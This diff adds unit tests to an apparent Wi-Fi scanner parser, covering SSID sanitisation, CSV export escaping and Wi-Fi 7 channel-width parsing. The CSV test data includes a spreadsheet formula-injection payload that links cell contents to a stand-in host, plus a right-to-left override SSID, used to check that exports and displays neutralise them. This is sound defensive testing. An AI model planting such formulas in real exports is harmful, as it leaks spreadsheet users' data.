@@ -54,6 +54,48 @@ private Q_SLOTS:
         QCOMPARE(bss.securityLabel(), QStringLiteral("WPA2-Personal"));
     }
 
+    void hiddenAndHostileSsids()
+    {
+        // Hidden networks pad the SSID with zero bytes: that is no SSID.
+        BssInfo hidden;
+        parseInformationElements(ie(0, {0, 0, 0, 0}), hidden);
+        QVERIFY(hidden.ssid.isEmpty());
+        QVERIFY(ssidFromBytes(QByteArray(8, '\0')).isEmpty());
+
+        // Control and bidi characters must not reach the screen or exports.
+        BssInfo hostile;
+        parseInformationElements(ie(0, {'a', '\n', 0xe2, 0x80, 0xae, 'b'}), hostile); // U+202E RIGHT-TO-LEFT OVERRIDE
+        QCOMPARE(hostile.ssid, QStringLiteral("a\uFFFD\uFFFDb"));
+        QCOMPARE(cleanSsid(QStringLiteral("x\u2028y\u0000")), QStringLiteral("x\uFFFDy\uFFFD"));
+        // Ordinary and emoji SSIDs (with a zero width joiner) stay as they are.
+        const QString emoji = QStringLiteral("Caf\u00e9 \U0001F468\u200D\U0001F469");
+        QCOMPARE(cleanSsid(emoji), emoji);
+    }
+
+    void csvFields_data()
+    {
+        QTest::addColumn<QString>("value");
+        QTest::addColumn<QString>("field");
+        QTest::newRow("plain") << "Office" << "Office";
+        QTest::newRow("empty") << "" << "";
+        QTest::newRow("comma") << "a,b" << "\"a,b\"";
+        QTest::newRow("quote") << "say \"hi\"" << "\"say \"\"hi\"\"\"";
+        QTest::newRow("cr") << "a\rb" << "\"a\rb\"";
+        QTest::newRow("formula") << "=HYPERLINK(\"http://x/?\"&A1)" << "\"'=HYPERLINK(\"\"http://x/?\"\"&A1)\"";
+        QTest::newRow("plus") << "+1" << "'+1";
+        QTest::newRow("minus") << "-1" << "'-1";
+        QTest::newRow("at") << "@SUM(A1)" << "'@SUM(A1)";
+        QTest::newRow("tab") << "\tx" << "'\tx";
+        QTest::newRow("leading cr") << "\rx" << "\"'\rx\"";
+        QTest::newRow("inner equals") << "a=b" << "a=b";
+    }
+    void csvFields()
+    {
+        QFETCH(QString, value);
+        QFETCH(QString, field);
+        QCOMPARE(csvField(value), field);
+    }
+
     void noRoamingFeatures()
     {
         BssInfo bss;
@@ -97,6 +139,19 @@ private Q_SLOTS:
         BssInfo owe;
         parseInformationElements(rsnIe({18}), owe);
         QCOMPARE(owe.securityLabel(), QStringLiteral("OWE"));
+
+        // Label and score share one classification (review B15).
+        BssInfo ftSaeExt;
+        parseInformationElements(rsnIe({25}), ftSaeExt);
+        QCOMPARE(ftSaeExt.akms, QStringList{QStringLiteral("FT-SAE-EXT")});
+        QCOMPARE(ftSaeExt.securityLabel(), QStringLiteral("WPA3-Personal"));
+        QVERIFY(ftSaeExt.securityKind().sae);
+
+        BssInfo fils;
+        parseInformationElements(rsnIe({14}), fils);
+        QCOMPARE(fils.akms, QStringList{QStringLiteral("FILS-SHA256")});
+        QCOMPARE(fils.securityLabel(), QStringLiteral("WPA2/3-Enterprise"));
+        QVERIFY(fils.securityKind().eap);
     }
 
     void bssLoad()
@@ -131,6 +186,25 @@ private Q_SLOTS:
         parseInformationElements(ie(255, {35, 0}) + ie(255, {36, 0x00, 0x00, 0x02, 0x00, 0xfc, 0xff, 37, 0x03, 39, 47, 0}), he6);
         QCOMPARE(he6.widthMhz, 160);
         QCOMPARE(he6.phy, QStringLiteral("ax"));
+
+        // EHT Operation, 320 MHz in 6 GHz: primary channel 37 in the 320 MHz
+        // channel around 31 (CCFS1); CCFS0 is the primary 160 MHz centre.
+        BssInfo eht320;
+        eht320.freqMhz = 6135;
+        parseInformationElements(ie(255, {35, 0}) + ie(255, {108, 0}) + ie(255, {106, 0x01, 0, 0, 0, 0, 0x04, 47, 31}), eht320);
+        QCOMPARE(eht320.widthMhz, 320);
+        QCOMPARE(eht320.centerFreqMhz, 6105);
+        QCOMPARE(eht320.phy, QStringLiteral("be"));
+        // Without operation information the element says nothing about the width.
+        BssInfo ehtNoInfo;
+        ehtNoInfo.freqMhz = 6135;
+        parseInformationElements(ie(255, {106, 0x00, 0, 0, 0, 0, 0x04, 47, 31}), ehtNoInfo);
+        QCOMPARE(ehtNoInfo.widthMhz, 20);
+        // Truncated: ignored.
+        BssInfo ehtShort;
+        ehtShort.freqMhz = 6135;
+        parseInformationElements(ie(255, {106, 0x01, 0, 0, 0, 0, 0x04}), ehtShort);
+        QCOMPARE(ehtShort.widthMhz, 20);
 
         BssInfo eht;
         parseInformationElements(ie(255, {35}) + ie(255, {108}), eht);
